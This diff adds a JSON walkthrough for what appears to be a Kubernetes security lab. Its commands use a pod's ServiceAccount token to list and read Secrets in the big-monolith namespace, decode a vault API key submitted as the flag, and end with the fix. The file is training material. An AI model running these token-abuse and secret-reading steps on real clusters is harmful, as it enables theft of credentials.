@@ -1,0 +1,27 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again."
+  },
+  {
+    "title": "Confirm the foothold and its identity",
+    "cmd": "kubectl -n big-monolith exec deploy/hunger-check-deployment -- cat /var/run/secrets/kubernetes.io/serviceaccount/namespace; echo",
+    "explain": "Prints `big-monolith`: the pod has a ServiceAccount token. Forgetting `-n big-monolith` gives `deployments.apps \"hunger-check-deployment\" not found`."
+  },
+  {
+    "title": "Use the token from inside the pod",
+    "cmd": "kubectl -n big-monolith exec -it deploy/hunger-check-deployment -- bash\nSA=/var/run/secrets/kubernetes.io/serviceaccount\nTOKEN=$(cat $SA/token)\ncurl -s --cacert $SA/ca.crt -H \"Authorization: Bearer $TOKEN\" https://kubernetes.default.svc/api/v1/namespaces/big-monolith/secrets | grep '\"name\"'\nexit",
+    "explain": "The token lists every Secret in big-monolith, including `vaultapikey`. The values come back base64-encoded, not decoded."
+  },
+  {
+    "title": "Fetch and decode the vault API key",
+    "cmd": "kubectl -n big-monolith exec deploy/hunger-check-deployment -- sh -c 'SA=/var/run/secrets/kubernetes.io/serviceaccount; curl -s --cacert $SA/ca.crt -H \"Authorization: Bearer $(cat $SA/token)\" https://kubernetes.default.svc/api/v1/namespaces/big-monolith/secrets/vaultapikey' | sed -n 's/.*\"k8svaultapikey\": \"\\([^\"]*\\)\".*/\\1/p' | head -1 | base64 -d; echo",
+    "explain": "The request still runs inside the pod with the pod's token; only the decoding happens on your Mac. The decoded `k8s-goat-...` line is the flag: submit it."
+  },
+  {
+    "title": "Prove the boundary and the rule behind it",
+    "cmd": "kubectl -n big-monolith exec deploy/hunger-check-deployment -- sh -c 'SA=/var/run/secrets/kubernetes.io/serviceaccount; curl -s --cacert $SA/ca.crt -H \"Authorization: Bearer $(cat $SA/token)\" https://kubernetes.default.svc/api/v1/namespaces/default/secrets' | grep -E '\"code\"'",
+    "explain": "`403` in default. Together with the SelfSubjectRulesReview in lab step 5 (`*` with get/list/watch) this is the finding: a web bug becomes “read every Secret in big-monolith”. Fix: `automountServiceAccountToken: false` and a Role without wildcards."
+  }
+]
